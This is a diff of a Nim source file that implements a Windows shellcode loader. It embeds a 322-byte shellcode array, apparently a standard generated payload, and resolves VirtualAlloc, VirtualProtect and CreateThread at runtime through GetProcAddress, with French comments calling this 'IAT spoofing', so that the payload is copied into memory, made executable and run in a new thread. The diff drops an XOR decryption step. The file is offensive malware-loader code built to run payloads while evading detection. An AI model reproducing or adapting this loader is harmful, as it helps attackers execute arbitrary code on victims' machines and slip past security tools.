@@ -1,6 +1,8 @@
+
 import winim/lean
 import winim/core
 
+    
 var shellcode: array[322, byte] = [
     byte 0xfc,0x48,0x81,0xe4,0xf0,0xff,
 0xff,0xff,0xe8,0xd0,0x00,0x00,0x00,0x41,0x51,0x41,0x50,0x52,
@@ -32,7 +34,6 @@ var shellcode: array[322, byte] = [
 0x64,0x6c,0x6c,0x00]
 
 
-
 proc iat_VirtualAlloc(kernel32:HMODULE,len:SIZE_T): LPVOID=
   let address_VirtualAlloc = GetProcAddress(kernel32,"VirtualAlloc")
   # pointeur de fonction
@@ -45,7 +46,7 @@ proc iat_VirtualAlloc(kernel32:HMODULE,len:SIZE_T): LPVOID=
 
   let pointer_VirtualAlloc = cast[VirtualAllocFunc](address_VirtualAlloc)
 
-  let buffer = pointer_VirtualAlloc(nil,len, MEM_COMMIT,PAGE_READ_WRITE)
+  let buffer = pointer_VirtualAlloc(nil,len, MEM_COMMIT,PAGE_READWRITE)
 
   return buffer
 
@@ -90,33 +91,18 @@ proc iat_CreateThread(kernel32:HMODULE,threadId:LPDWORD,mem_allocated:LPTHREAD_S
   return handle
 
 
-
-proc xor_tab(tab: array[322,byte]): array[322,byte] =
-    var copy: array[322,byte] = tab
-    for i in 0 ..< tab.len:
-        copy[i] = tab[i] xor 0x41
-    return copy
-
-    
 proc Main() =
-  # Déchiffrement XOR
-  let shellcode_decrypted = xor_tab(shellcode)
-
-  # IAT Spoofing
   let kernel32 = LoadLibraryA("kernel32.dll")
-  let allocated = iat_VirtualAlloc(kernel32, shellcode_decrypted.len)
 
-  copyMem(allocated, unsafeAddr shellcode_decrypted[0], shellcode_decrypted.len)
+  let allocated = iat_VirtualAlloc(kernel32, shellcode.len)
+
+  copyMem(allocated, unsafeAddr shellcode[0], shellcode.len)
 
   var oldProtect: DWORD
-  let iat_protect = iat_VirtualProtect(kernel32, allocated, shellcode_decrypted.len, PAGE_EXECUTE_READ, addr oldProtect)
-
-  if iat_protect == 0:
-    echo "VirtualProtect failed"
-    quit(1)
+  discard iat_VirtualProtect(kernel32,allocated, cast[SIZE_T](shellcode.len), PAGE_EXECUTE_READ, addr oldProtect)
 
   var threadId: DWORD
-  let thread = iat_CreateThread(kernel32, addr threadId, cast[LPTHREAD_START_ROUTINE](allocated))
+  let thread = iat_CreateThread(kernel32,addr threadId,cast[LPTHREAD_START_ROUTINE](allocated))
 
   if thread == 0:
     echo "Thread creation failed"
